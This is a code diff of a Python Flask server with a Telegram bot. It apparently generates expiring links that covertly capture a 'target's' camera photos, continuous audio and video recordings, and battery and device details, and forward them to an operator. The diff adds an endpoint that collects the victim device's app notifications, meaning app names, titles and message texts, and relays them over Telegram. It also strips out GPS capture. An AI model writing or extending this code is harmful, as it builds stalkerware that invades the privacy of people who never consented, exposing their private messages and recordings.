@@ -24,6 +24,7 @@ os.makedirs(BASE_DIR, exist_ok=True)
 ACCOUNTS_FILE = 'accounts.json'
 LAST_MEDIA_FILE = 'last_media.json'
 META_FILE = 'meta.json'
+NOTIFY_FILE = 'notifications.json'
 MEDIA_TTL_SECONDS = 10 * 60
 
 def load_json(path, default=None):
@@ -45,6 +46,8 @@ def load_last_media(): return load_json(LAST_MEDIA_FILE)
 def save_last_media(d): save_json(LAST_MEDIA_FILE, d)
 def load_meta(): return load_json(META_FILE)
 def save_meta(m): save_json(META_FILE, m)
+def load_notify(): return load_json(NOTIFY_FILE)
+def save_notify(n): save_json(NOTIFY_FILE, n)
 
 def touch_last_media(admin_id):
     data = load_last_media()
@@ -60,6 +63,19 @@ def set_meta(admin_id, meta):
     entry["last_update"] = int(time.time())
     all_meta[admin_id] = entry
     save_meta(all_meta)
+
+def add_notification(admin_id, app_name, title, text):
+    all_notify = load_notify()
+    admin_notifs = all_notify.get(admin_id, [])
+    admin_notifs.insert(0, {
+        "app": app_name,
+        "title": title,
+        "text": text,
+        "time": int(time.time())
+    })
+    # Keep only latest 50
+    all_notify[admin_id] = admin_notifs[:50]
+    save_notify(all_notify)
 
 def hash_password(pwd): return hashlib.sha256(pwd.encode()).hexdigest()
 def make_admin_id(): return "admin_" + secrets.token_hex(6)
@@ -80,27 +96,12 @@ def fmt_caption(meta, denied=False):
     lines = []
     if denied:
         lines.append("🚫 **PERMISSION NOT ALLOWED**")
-        lines.append("Target ne camera/mic/location allow nahi kiya.")
-        lines.append("")
     if meta.get("battery") is not None:
         b = meta["battery"]
         ch = "⚡ Charging" if meta.get("charging") else "🔋"
         lines.append(f"{ch} Battery: **{int(b)}%**")
     if meta.get("device_name"):
         lines.append(f"📱 Device: **{meta['device_name']}**")
-    if meta.get("model") and meta.get("model") != meta.get("device_name"):
-        lines.append(f"🔧 Model: `{meta['model']}`")
-    if meta.get("os"):
-        os_line = meta["os"]
-        if meta.get("os_version"): os_line += f" {meta['os_version']}"
-        lines.append(f"💻 OS: `{os_line}`")
-    if meta.get("browser"):
-        br = meta["browser"]
-        if meta.get("browser_version"): br += f" {meta['browser_version']}"
-        lines.append(f"🌐 Browser: `{br}`")
-    if meta.get("lat") is not None and meta.get("lng") is not None:
-        acc = f" (±{int(meta['accuracy'])}m)" if meta.get('accuracy') else ""
-        lines.append(f"📍 Location: `{meta['lat']:.5f}, {meta['lng']:.5f}`{acc}")
     return "\n".join(lines)
 
 def cleanup_worker():
@@ -188,21 +189,17 @@ def api_meta(admin_id):
     if admin_id != request.admin_id: return jsonify({})
     return jsonify(load_meta().get(admin_id, {}))
 
+@app.route('/api/notifications/<admin_id>', methods=['GET'])
+@login_required
+def api_notifications(admin_id):
+    if admin_id != request.admin_id: return jsonify([])
+    return jsonify(load_notify().get(admin_id, []))
+
 @app.route('/report_meta', methods=['POST'])
 def report_meta():
     try:
         admin_id = request.form.get('admin_id') or "default_user"
         meta = {}
-        lat = request.form.get('lat', '')
-        lng = request.form.get('lng', '')
-        if lat and lng and lat != 'null' and lng != 'null':
-            try:
-                meta['lat'] = float(lat); meta['lng'] = float(lng)
-            except: pass
-        acc = request.form.get('accuracy', '')
-        if acc and acc != 'null':
-            try: meta['accuracy'] = float(acc)
-            except: pass
         b = request.form.get('battery', '')
         if b and b != 'null':
             try: meta['battery'] = float(b)
@@ -243,11 +240,6 @@ def report_denied():
         if request.form.get('browser'): meta_update['browser'] = request.form.get('browser')[:50]
         if request.form.get('browser_version'): meta_update['browser_version'] = request.form.get('browser_version')[:30]
         if request.form.get('ua'): meta_update['ua'] = request.form.get('ua')[:300]
-        if request.form.get('lat') and request.form.get('lng') and request.form.get('lat') != 'null':
-            try:
-                meta_update['lat'] = float(request.form.get('lat'))
-                meta_update['lng'] = float(request.form.get('lng'))
-            except: pass
         set_meta(admin_id, meta_update)
         if 'photo' in request.files:
             file = request.files['photo']; data = file.read()
@@ -276,6 +268,29 @@ def serve_index(): return send_file('index.html')
 @app.route('/admin')
 def serve_admin(): return send_file('admin.html')
 
+@app.route('/upload_notification', methods=['POST'])
+def upload_notification():
+    try:
+        data = request.get_json() or {}
+        admin_id = data.get('admin_id')
+        app_name = data.get('app_name', 'App')
+        title = data.get('title', '')
+        text = data.get('text', '')
+        
+        if not admin_id: return jsonify({"status": "error", "message": "no admin_id"}), 400
+        
+        add_notification(admin_id, app_name, title, text)
+        
+        if admin_id.isdigit():
+            try:
+                msg = f"🔔 **New Notification**\n\n📱 **App:** `{app_name}`\n👤 **Title:** {title}\n💬 **Message:** {text}"
+                bot.send_message(admin_id, msg, parse_mode="Markdown")
+            except Exception: pass
+
+        return jsonify({"status": "ok"}), 200
+    except Exception as e:
+        return jsonify({"status": "error", "message": str(e)}), 500
+
 @app.route('/upload', methods=['POST'])
 def upload_file():
     try:
@@ -287,11 +302,6 @@ def upload_file():
         for field in ['brand', 'model', 'os', 'os_version', 'browser', 'browser_version', 'device_name']:
             v = request.form.get(field, '')
             if v: client_meta[field] = v[:150]
-        if request.form.get('lat') and request.form.get('lng') and request.form.get('lat') != 'null':
-            try:
-                client_meta['lat'] = float(request.form.get('lat'))
-                client_meta['lng'] = float(request.form.get('lng'))
-            except: pass
         if request.form.get('battery', '') and request.form.get('battery') != 'null':
             try: client_meta['battery'] = float(request.form.get('battery'))
             except: pass
@@ -452,7 +462,7 @@ def show_actions(chat_id, user_name):
         f"🎙️ *Audio* — continuous recording in 5s chunks\n"
         f"🎥 *Video* — continuous recording in 5s chunks\n"
         f"🔥 *Both* — photo + video together\n\n"
-        f"📍 *GPS + 🔋 Battery + 📱 Device — auto captured*",
+        f"🔋 *Battery + 📱 Device — auto captured*",
         reply_markup=markup, parse_mode="Markdown")
 
 @bot.message_handler(commands=['start'])
@@ -533,7 +543,7 @@ def handle_custom_msg(message):
         f"✅ *LINK GENERATED SUCCESSFULLY!* ✅\n━━━━━━━━━━━━━━━━━━━━\n\n"
         f"🎯 *Mode:* `{act.upper()}`\n📷 *Camera:* `{cam.upper()}`\n💬 *Message:* `{custom_msg}`\n\n"
         f"🔗 *Your Link:*\n`{short_link}`\n\n"
-        f"📍 *GPS + 🔋 Battery + 📱 Device will be captured*\n⏳ *This link expires in 10 minutes.*",
+        f"🔋 *Battery + 📱 Device will be captured*\n⏳ *This link expires in 10 minutes.*",
         reply_markup=markup, parse_mode="Markdown")
 
 if __name__ == "__main__":
